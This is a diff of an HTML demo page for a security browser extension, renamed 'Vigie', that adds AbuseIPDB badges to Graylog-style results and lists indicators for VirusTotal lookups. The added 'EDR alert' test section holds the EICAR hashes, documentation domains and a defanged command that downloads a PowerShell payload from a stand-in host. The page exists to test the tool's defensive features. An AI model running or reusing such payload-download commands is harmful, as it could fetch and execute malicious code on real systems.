@@ -3,7 +3,7 @@
 <head>
   <meta charset="utf-8">
   <meta name="viewport" content="width=device-width, initial-scale=1">
-  <title>Graylog AbuseIPDB Lookup — page de démonstration</title>
+  <title>Vigie — page de démonstration</title>
   <style>
     body { font: 14px/1.5 system-ui, sans-serif; margin: 2rem auto; max-width: 900px; padding: 0 1rem; color: #1f2328; }
     h1 { font-size: 1.4rem; }
@@ -19,17 +19,19 @@
   </style>
 </head>
 <body>
-  <h1>Graylog AbuseIPDB Lookup — page de démonstration</h1>
+  <h1>Vigie — page de démonstration</h1>
 
   <p class="note">
     Cette page reproduit la structure HTML des résultats Graylog pour tester
-    l'extension sans instance Graylog.<br>
-    <em>This page mimics Graylog's search result markup so the extension can
-    be tested without a Graylog server.</em><br><br>
+    les badges sans instance Graylog, et contient des hashes, domaines et URL
+    (en bas) pour tester la popup.<br>
+    <em>This page mimics Graylog's search result markup so the badges can be
+    tested without a Graylog server, and lists hashes, domains and URLs (at the
+    bottom) to test the popup.</em><br><br>
     1. Saisissez une clé API AbuseIPDB dans l'onglet <strong>Paramètres</strong>
     de l'extension (compte gratuit : <a href="https://www.abuseipdb.com/register">abuseipdb.com</a>).<br>
-    2. Cliquez sur l'icône de l'extension → <strong>Activer sur ce site</strong>
-    et acceptez la demande du navigateur.<br>
+    2. Cliquez sur l'icône de l'extension → <strong>Activer</strong> (en bas de
+    la liste des IP) et acceptez la demande du navigateur.<br>
     3. La colonne <code>o365_audit_ClientIP</code> et les colonnes ne contenant
     que des IP (<code>source</code>, <code>remip</code>) reçoivent un badge ; la
     colonne <code>logdesc</code>, dont le texte contient une IP, est ignorée.<br>
@@ -38,7 +40,11 @@
     seuls les <strong>champs à analyser</strong> listés (par défaut
     <code>o365_audit_ClientIP</code>) reçoivent un badge.<br>
     5. Avec <strong>Toutes les IP</strong>, les IP au milieu d'un texte
-    (<code>logdesc</code>) reçoivent aussi un badge, une par adresse.
+    (<code>logdesc</code>) reçoivent aussi un badge, une par adresse.<br>
+    6. Avec une clé VirusTotal, cliquez sur l'icône : les sections
+    <strong>Hashes</strong> et <strong>Domaines et URL</strong> listent les
+    indicateurs de la section « Alerte EDR » ci-dessous. L'option
+    <strong>Badges de hash</strong> ajoute un badge à côté de chaque hash.
   </p>
 
   <h2>Widget d'agrégation / Aggregation widget</h2>
@@ -85,6 +91,20 @@
     <dt>o365_audit_ClientIP</dt><dd>9.9.9.9</dd>
     <dt>gl2_remote_ip</dt><dd>4.2.2.2</dd>
     <dt>message</dt><dd>UserLoggedIn</dd>
+  </dl>
+  <h2>Alerte EDR / EDR alert</h2>
+  <p>
+    Indicateurs de test inoffensifs (fichier de test antivirus EICAR, domaines
+    réservés à la documentation). / Harmless test indicators (EICAR antivirus
+    test file, documentation domains).
+  </p>
+  <dl>
+    <dt>SHA-256</dt><dd><code>275a021bbfb6489e54d471899f7db9d1663fc695ec2fe2a2c4538aabf651fd0f</code></dd>
+    <dt>SHA-1</dt><dd><code>3395856ce81f2b7382dee72602f798b642f14140</code></dd>
+    <dt>MD5</dt><dd><code>44d88612fea8a8f36de82e1278abb02f</code></dd>
+    <dt>Ligne de commande</dt><dd><code>curl hxxp://www.example[.]com/payload -o update.ps1</code></dd>
+    <dt>Requête DNS</dt><dd>login.example.net</dd>
+    <dt>Connexion</dt><dd>203.0.113.66:443</dd>
   </dl>
 </body>
 </html>
